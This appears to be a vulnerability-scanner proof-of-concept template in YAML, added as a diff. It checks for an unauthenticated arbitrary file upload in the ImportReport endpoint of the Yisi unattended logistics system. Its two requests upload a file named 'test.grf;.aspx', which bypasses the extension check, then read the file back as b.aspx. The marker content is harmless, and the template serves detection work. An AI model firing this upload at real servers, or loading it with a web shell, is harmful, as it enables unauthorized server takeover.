@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3173
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Sys_ReportFile/ImportReport?encode=b
+    Headers: 'Content-Type: multipart/form-data; boundary=00content0boundary00'
+    PostData: "--00content0boundary00\r\nContent-Disposition: form-data; name=\"file\"; filename=\"test.grf;.aspx\"\r\n\r\ntsstest123\r\n--00content0boundary00--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /GRF/Custom/b.aspx
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 易思智能物流无人值守系统ImportReport任意文件上传漏洞
+    Description: |-
+      易思无人值守智能物流系统是一款集成了人工智能、机器人技术和物联网技术的创新产品。它能够自主完成货物存储、检索、分拣、装载以及配送等物流作业，帮助企业实现无人值守的智能物流运营，提高效率、降低成本，为现代物流行业带来新的发展机遇。Sys_ReportFile/ImportReport接口处存在任意文件上传漏洞，未经授权的攻击者可通过此漏洞上传恶意后门文件，从而获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文给出完整数据包与结果路径 http://xx.xx.xx.xx/GRF/Custom/b.aspx（;分号绕过+encode参数决定保存名b.aspx，未授权上传）；第二步读回 /GRF/Custom/b.aspx，响应含上传内容标记串。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: web.body=="易思无人值守智能物流" - 登录页面
+  en:
+    Name: ImportReport Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: ImportReport
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/uklfg9x4h2md4vgi
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
